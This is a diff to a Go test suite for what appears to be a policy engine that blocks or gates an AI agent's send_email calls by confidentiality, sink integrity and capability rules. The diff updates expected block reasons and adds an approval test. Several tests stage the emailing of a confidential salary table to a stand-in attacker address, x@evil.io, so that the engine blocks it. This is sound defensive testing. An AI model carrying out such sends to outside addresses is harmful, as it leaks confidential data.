@@ -47,7 +47,7 @@ func TestSpec11ExampleBlocksWithAllThreeReasons(t *testing.T) {
 	out := e.call("send_email", mailArgs(ref(to), ref(body)))
 	wantBlocked(t, out, "SINK_INTEGRITY")
 	d := e.lastDecision()
-	want := []string{"SINK_INTEGRITY:to", "CONFIDENTIALITY_EXCEEDS_READERS:body", "CAPABILITY_CONSTRAINT:" + e.tool("send_email") + ".to_domains"}
+	want := []string{"SINK_INTEGRITY:to", "CAPABILITY_CONSTRAINT:" + e.tool("send_email") + ".to_domains"}
 	slices.Sort(want)
 	got := slices.Clone(d.Reasons)
 	slices.Sort(got)
@@ -107,7 +107,21 @@ func TestExecutorRunsOnlyAfterAllow(t *testing.T) {
 func TestExternalRecipientConfidentialBody(t *testing.T) {
 	e := newEnv(t, envOpts{})
 	body := e.val("salary table", "text", confExec)
-	wantBlocked(t, e.call("send_email", mailArgs(lit("x@evil.io"), ref(body))), "CONFIDENTIALITY_EXCEEDS_READERS")
+	wantBlocked(t, e.call("send_email", mailArgs(lit("x@evil.io"), ref(body))), "CAPABILITY_CONSTRAINT")
+}
+
+// Sharing a confidential value on request: covered recipients pass, uncovered ones need approval
+// (any level), and the approval reason names the readers rule.
+func TestUncoveredInternalRecipientNeedsApprovalCoveredDoesNot(t *testing.T) {
+	e := newEnv(t, envOpts{})
+	body := e.val("salary table", "text", confExec)
+	out := e.call("send_email", mailArgs(lit("alice@acme.test"), ref(body)))
+	if out.Status != StatusPendingApproval {
+		t.Fatalf("%+v", out)
+	}
+	if d := e.lastDecision(); d.Effect != "require_approval" || !slices.Contains(d.Reasons, "CONFIDENTIALITY_EXCEEDS_READERS:body") {
+		t.Fatalf("%+v", d)
+	}
 }
 
 func TestURLEmbedsNonPublicData(t *testing.T) {
@@ -206,7 +220,7 @@ func TestThirdDenialHaltsRunAndRevokes(t *testing.T) {
 	e := newEnv(t, envOpts{})
 	body := e.val("x", "text", confExec)
 	for i := 0; i < 3; i++ {
-		wantBlocked(t, e.call("send_email", mailArgs(lit("x@evil.io"), ref(body))), "CONFIDENTIALITY_EXCEEDS_READERS")
+		wantBlocked(t, e.call("send_email", mailArgs(lit("x@evil.io"), ref(body))), "CAPABILITY_CONSTRAINT")
 	}
 	if st := e.q(`SELECT status::text||'/'||denials_count FROM runs WHERE id=$1`, e.run); st != "halted/3" {
 		t.Fatalf("run %s", st)
